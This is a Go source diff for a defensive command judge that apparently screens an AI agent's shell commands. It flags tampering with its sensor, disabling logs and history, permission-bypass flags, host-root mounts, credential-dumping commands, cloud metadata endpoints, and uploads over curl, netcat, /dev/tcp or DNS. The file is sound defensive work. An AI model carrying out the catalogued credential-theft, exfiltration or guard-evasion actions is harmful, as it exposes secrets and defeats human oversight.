+			add(HostDefenceOff)
+		}
+	case "xattr":
+		if c.Has("com.apple.quarantine") && shortFlag(c, "d") || shortFlag(c, "c") {
+			add(HostDefenceOff)
+		}
+	case "history":
+		if shortFlag(c, "c") {
+			add(HostDefenceOff)
+		}
+	case "unset":
+		if c.Has("HISTFILE") {
+			add(HostDefenceOff)
+		}
+	case "set-mppreference", "netsh", "wevtutil", "clear-eventlog":
+		t := strings.ToLower(c.Text())
+		if strings.Contains(t, "disable") || strings.Contains(t, "state off") || strings.Contains(t, " cl ") || c.Name() == "clear-eventlog" {
+			add(HostDefenceOff)
+		}
+	case "claude":
+		if c.Has("--dangerously-skip-permissions", "bypassPermissions", "--permission-mode=bypassPermissions", "--allow-dangerously-skip-permissions") || c.Has("mcp") && c.Has("add", "add-json") {
+			add(GuardAgentSettings)
+		}
+	}
+}
+
+var reSetuid = regexp.MustCompile(`^(?:[augo]*u?[augo]*\+[rwx]*s|[2467]\d{3})$`)
+
+// hostMount spots -v /:/host, -v /etc:..., and the Docker socket.
+func hostMount(c *shell.Command) bool {
+	for i, a := range c.Args {
+		t := a.Text
+		if t == "-v" || t == "--volume" || t == "--mount" {
+			if i+1 == len(c.Args) {
+				break
+			}
+			t = c.Args[i+1].Text
+		} else if r, ok := strings.CutPrefix(t, "--volume="); ok {
+			t = r
+		} else if r, ok := strings.CutPrefix(t, "--mount="); ok {
+			t = r
+		} else {
+			continue
+		}
+		if strings.Contains(t, "docker.sock") {
+			return true
+		}
+		for _, kv := range strings.Split(t, ",") {
+			if s, ok := strings.CutPrefix(kv, "source="); ok {
+				t = s + ":"
+			} else if s, ok := strings.CutPrefix(kv, "src="); ok {
+				t = s + ":"
+			}
+		}
+		src, _, ok := strings.Cut(t, ":")
+		if ok && (src == "/" || src == "/etc" || src == "/root" || src == "~" || src == "/var/run") {
+			return true
+		}
+	}
+	return false
+}
+
+// gitSub returns git's subcommand and what follows it. `git -c k=v ...`
+// returns "-c" when a -c option is given.
+func gitSub(c *shell.Command) (string, []string) {
+	a := texts(c.Args)
+	for i := 1; i < len(a); i++ {
+		switch {
+		case a[i] == "-c" && i+1 < len(a):
+			if k := strings.ToLower(a[i+1]); strings.HasPrefix(k, "core.") || strings.HasPrefix(k, "credential.") || strings.HasPrefix(k, "http.") || strings.HasPrefix(k, "alias.") || strings.HasPrefix(k, "filter.") {
+				return "-c", a[i+1:]
+			}
+			i++
+		case a[i] == "-C" || a[i] == "--git-dir" || a[i] == "--work-tree":
+			i++
+		case strings.HasPrefix(a[i], "-"):
+		default:
+			return a[i], a[i+1:]
+		}
+	}
+	return "", nil
+}
+
+// ---- the sensor itself ----
+
+func (j *judge) guard() {
+	c := j.c
+	t := strings.ToLower(c.Text())
+	if !strings.Contains(t, "aiaiowe") && !strings.Contains(t, "tetragon") {
+		return
+	}
+	hit := false
+	switch c.Name() {
+	case "kill", "pkill", "killall", "taskkill", "stop-process":
+		hit = true
+	case "launchctl":
+		hit = c.Has("unload", "bootout", "remove", "stop", "disable", "kill")
+	case "systemctl", "service":
+		hit = c.Has("stop", "disable", "mask", "kill")
+	case "brew", "apt", "apt-get", "dnf":
+		hit = c.Has("uninstall", "remove", "rm", "unlink", "purge")
+	case "aiaiowe-uninstall", "uninstall.sh":
+		hit = true
+	}
+	if hit {
+		j.f.add(GuardTamper)
+	}
+}
+
+// ---- credentials ----
+
+func (j *judge) credentialCommands() {
+	c := j.c
+	t := " " + c.Text() + " "
+	hit := false
+	switch c.Name() {
+	case "security":
+		hit = c.Has("dump-keychain", "export", "find-generic-password", "find-internet-password", "find-key")
+	case "gh":
+		hit = strings.Contains(t, " auth token ") || c.Has("--show-token")
+	case "gcloud":
+		hit = c.Has("print-access-token", "print-identity-token", "print-refresh-token")
+	case "aws":
+		hit = c.Has("export-credentials", "get-session-token", "get-secret-value", "get-login-password") || c.Has("--with-decryption")
+	case "az":
+		hit = c.Has("get-access-token") || strings.Contains(t, " keyvault secret show ")
+	case "kubectl", "oc":
+		hit = c.Has("get", "describe") && (c.Has("secret", "secrets") || hasPrefix(c, "secret/", "secrets/")) || c.Has("--raw") && c.Has("view")
+	case "vault":
+		hit = c.Has("read") || strings.Contains(t, " kv get ") || strings.Contains(t, " token ")
+	case "op":
+		hit = c.Has("read", "item", "inject")
+	case "pass":
+		// "pass" is also a common name for a test helper: pass "step ok".
+		hit = c.Has("show") || len(c.Args) == 2 && strings.Contains(c.Args[1].Text, "/") && !strings.Contains(c.Args[1].Text, " ")
+	case "secret-tool", "bw", "lpass", "doppler":
+		hit = c.Has("lookup", "get", "list", "show", "export", "download", "search")
+	case "gpg", "gpg2":
+		hit = hasPrefix(c, "--export-secret")
+	case "ssh-add":
+		hit = c.Has("-L")
+	case "env", "printenv", "set", "export":
+		// A dump of the environment is only a leak once it goes somewhere.
+		hit = len(c.Args) == 1 && anyCmd(j.pipes[c.Pipe], func(p *shell.Command) bool { return p.Stage > c.Stage && sendsInput(p) })
+	}
+	if reMetadata.MatchString(t) {
+		hit = true
+	}
+	if hit {
+		j.f.add(SecretCommand)
+	}
+}
+
+var reMetadata = regexp.MustCompile(`\b169\.254\.169\.254\b|\bmetadata\.google\.internal\b|\b169\.254\.170\.2\b|\bfd00:ec2::254\b|\b100\.100\.100\.200\b`)
+
+// ---- uploads ----
+
+func isNetcat(n string) bool { return n == "nc" || n == "ncat" || n == "netcat" || n == "telnet" }
+
+// sendsInput reports whether c sends its standard input over the network.
+func sendsInput(c *shell.Command) bool {
+	n := c.Name()
+	if isNetcat(n) || n == "socat" || n == "ssh" {
+		return true
+	}
+	if !isDownload(c) {
+		return false
+	}
+	for i, a := range c.Args {
+		if (a.Text == "@-" || strings.HasSuffix(a.Text, "=@-")) || a.Text == "-T" && i+1 < len(c.Args) && c.Args[i+1].Text == "-" || strings.HasPrefix(a.Text, "-") && strings.HasSuffix(a.Text, "@-") {
+			return true
+		}
+	}
+	return false
+}
+
+// uploads finds a file leaving for any host, allow-listed or not: a file
+// sent to a gist or a repository on an approved site is still gone.
+func (j *judge) uploads() {
+	c := j.c
+	n := c.Name()
+	hit := false
+	switch {
+	case n == "curl":
+		for i, a := range c.Args {
+			next := ""
+			if i+1 < len(c.Args) {
+				next = c.Args[i+1].Text
+			}
+			switch t := a.Text; {
+			case t == "-T" || t == "--upload-file" || strings.HasPrefix(t, "--upload-file=") || strings.HasPrefix(t, "-T"):
+				hit = true
+			case t == "-d" || strings.HasPrefix(t, "--data") && !strings.HasPrefix(t, "--data-raw"):
+				hit = hit || dataFile(next) || strings.Contains(t, "=@")
+			case strings.HasPrefix(t, "-d@"):
+				hit = true
+			case t == "-F" || t == "--form":
+				hit = hit || strings.Contains(next, "=@") || strings.Contains(next, "=<")
+			}
+		}
+	case n == "wget":
+		hit = hasPrefix(c, "--post-file", "--body-file")
+	case n == "gh":
+		t := " " + c.Text() + " "
+		hit = strings.Contains(t, " gist create ") || strings.Contains(t, " release upload ")
+	case n == "aws" && c.Has("s3"):
+		ops := operands(c)
+		hit = c.Has("cp", "sync", "mv") && len(ops) > 2 && strings.HasPrefix(ops[len(ops)-1].Text, "s3://") && !strings.HasPrefix(ops[len(ops)-2].Text, "s3://")
+	case n == "dig" || n == "nslookup" || n == "host":
+		// Data in a DNS name: dig $(...).example.com
+		for _, a := range c.Args {
+			hit = hit || strings.Contains(a.Text, "$(") && strings.Contains(a.Text, ").")
+		}
+	}
+	if hit && !allLoopback(commandHosts(c, texts(c.Args))) {
+		j.f.add(EgressUpload)
+	}
+}
+
+func dataFile(s string) bool {
+	return strings.HasPrefix(s, "@") && s != "@-" || strings.Contains(s, "=@") || strings.HasPrefix(s, "$(") // the output of a command
+}
+
+func allLoopback(hosts []string) bool {
+	for _, h := range hosts {
+		if !isLoopback(h) {
+			return false
+		}
+	}
+	return len(hosts) > 0
+}
+
+func (j *judge) gitPush(protected *regexp.Regexp) {
+	c := j.c
+	if c.Name() != "git" {
+		return
+	}
+	at := slices.IndexFunc(c.Args, func(w shell.Word) bool { return w.Text == "push" })
+	if at < 0 {
+		return
+	}
+	push := shell.Command{Args: c.Args[at:]}
+	force := shortFlag(&push, "f") || hasPrefix(&push, "--force")
+	del := shortFlag(&push, "d") || push.Has("--delete")
+	if push.Has("--mirror") {
+		j.f.add(BashForcePush)
+	}
+	for _, r := range operands(&push) {
+		if (force || del || strings.HasPrefix(r.Text, "+") || strings.HasPrefix(r.Text, ":")) && protected.MatchString(" "+r.Text+" ") {
+			j.f.add(BashForcePush)
+		}
+	}
+}
+
+// ---- what the text rules see ----
+
+// messageFlags carry prose, not actions.
+var messageFlags = map[string][]string{
+	"git": {"-m", "--message", "-am", "--grep", "-S", "-G"},
+	"gh":  {"-b", "--body", "-t", "--title", "-m", "--message", "-n", "--notes", "--subject"},
+}
+
+var searchTools = []string{"grep", "egrep", "fgrep", "rg", "ag", "ack"}
+
+func (j *judge) isSearch() bool { return slices.Contains(searchTools, j.c.Name()) }
+
+// visibleWords returns the arguments and redirect targets of the command,
+// without commit messages, search patterns and similar prose.
+func (j *judge) visibleWords() []string {
+	c := j.c
+	name := c.Name()
+	flags := messageFlags[name]
+	pattern := slices.Contains(searchTools, name) && !c.Has("-e", "-f", "--file", "--regexp", "--files")
+	var out []string
+	skip := false
+	for i, a := range c.Args {
+		t := a.Text
+		if skip {
+			skip = false
+			continue
+		}
+		if t == shell.XArgs {
+			continue
+		}
+		if slices.Contains(flags, t) {
+			skip = true
+			continue
+		}
+		if f, _, ok := strings.Cut(t, "="); ok && slices.Contains(flags, f) {
+			continue
+		}
+		if pattern && i > 0 && !strings.HasPrefix(t, "-") {
+			pattern = false
+			continue
+		}
+		if slices.Contains(searchTools, name) && (t == "-e" || t == "--regexp") {
+			skip = true
+			continue
+		}
+		out = append(out, t)
+	}
+	for _, r := range c.Redirs {
+		out = append(out, r.Target.Text)
+	}
+	for _, a := range c.Assign {
+		if n, _, _ := strings.Cut(a, "="); strings.HasSuffix(strings.ToLower(n), "_proxy") { // HTTPS_PROXY=http://...
+			out = append(out, a)
+		}
+	}
+	return out
+}
+
+// commandHosts lists the network hosts a command names.
+func commandHosts(c *shell.Command, words []string) []string {
+	out := textHosts(strings.Join(words, " "))
+	add := func(h string) {
+		h = strings.ToLower(strings.Trim(h, "[]"))
+		if h != "" && !strings.ContainsAny(h, "$/ *\x00") {
+			out = appendUnique(out, h)
+		}
+	}
+	ops := texts(operands(c))
+	switch n := c.Name(); {
+	case n == "curl" || n == "wget":
+		// curl evil.example/x works without a scheme.
+		skip := false
+		for i, a := range c.Args {
+			t := a.Text
+			switch {
+			case i == 0:
+			case skip:
+				skip = false
+			case t == "--connect-to" || t == "--resolve":
+				skip = true
+			case strings.HasPrefix(t, "--"):
+				skip = !strings.Contains(t, "=") && !slices.Contains(bareLong, t)
+			case strings.HasPrefix(t, "-"):
+				if n == "curl" {
+					skip = len(t) > 1 && strings.Contains("HdXoFTuAebcKmxwrECDhPQtUyYz", t[len(t)-1:])
+				} else {
+					skip = len(t) == 2 && strings.Contains("OoPUaeitTwQ", t[1:])
+				}
+			case !strings.Contains(t, "://"):
+				if m := reBareHost.FindStringSubmatch(t); m != nil {
+					add(m[1])
+				}
+			}
+		}
+	case n == "ssh" || n == "sftp" || n == "scp" || n == "rsync" || n == "git" && slices.ContainsFunc(ops, func(s string) bool {
+		return s == "clone" || s == "push" || s == "fetch" || s == "pull" || s == "remote"
+	}):
+		for i, o := range ops {
+			if m := reRemote.FindStringSubmatch(o); m != nil && !strings.Contains(o, "://") {
+				add(m[1])
+			} else if n == "ssh" && i == 0 {
+				_, h, ok := strings.Cut(o, "@")
+				if !ok {
+					h = o
+				}
+				if strings.ContainsAny(h, ".:") {
+					add(h)
+				}
+			}
+		}
+	case isNetcat(n) && len(ops) > 1:
+		add(ops[0])
+	case n == "socat" || n == "openssl":
+		for _, a := range c.Args {
+			if m := reSocatHost.FindStringSubmatch(a.Text); m != nil {
+				add(m[1])
+			}
+		}
+		if n == "openssl" {
+			for i, a := range c.Args {
+				if a.Text == "-connect" && i+1 < len(c.Args) {
+					h, _, _ := strings.Cut(c.Args[i+1].Text, ":")
+					add(h)
+				}
+			}
+		}
+	}
+	for _, r := range c.Redirs {
+		if p := strings.Split(r.Target.Text, "/"); len(p) > 3 && p[1] == "dev" && (p[2] == "tcp" || p[2] == "udp") {
+			add(p[3])
+		}
+	}
+	return out
+}
+
+var (
+	reBareHost  = regexp.MustCompile(`^(?:[^/@\s]+@)?((?:[A-Za-z0-9_-]+\.)+[A-Za-z]{2,}|\d{1,3}(?:\.\d{1,3}){3}|localhost)(?::\d+)?(?:[/?#]|$)`)
+	reRemote    = regexp.MustCompile(`^(?:[\w.-]+@)?((?:[A-Za-z0-9_-]+\.)+[A-Za-z0-9]+):`)
+	reSocatHost = regexp.MustCompile(`(?i)^(?:tcp|udp|openssl|ssl)[46]?(?:-connect)?:([^:,]+):`)
+	bareLong    = []string{"--silent", "--show-error", "--fail", "--location", "--insecure", "--verbose", "--compressed", "--head", "--include",
+		"--remote-name", "--no-progress-meter", "--quiet", "--no-check-certificate", "--fail-with-body", "--globoff", "--get", "--http2",
+		"--http1.1", "--progress-bar", "--remote-header-name", "--continue", "--spider", "--no-verbose", "--ipv4", "--ipv6", "--parallel", "--create-dirs", "--mirror"}
+)
+
+// textHosts finds hosts by pattern, wherever they are in s.
+func textHosts(s string) []string {
+	var out []string
+	for _, m := range reURLHost.FindAllStringSubmatch(s, -1) {
+		out = appendUnique(out, strings.ToLower(m[2]))
+	}
+	for _, re := range []*regexp.Regexp{reSSHHost, reNetcatHost} {
+		for _, m := range re.FindAllStringSubmatch(s, -1) {
+			out = appendUnique(out, strings.ToLower(m[1]))
+		}
+	}
+	return out
+}
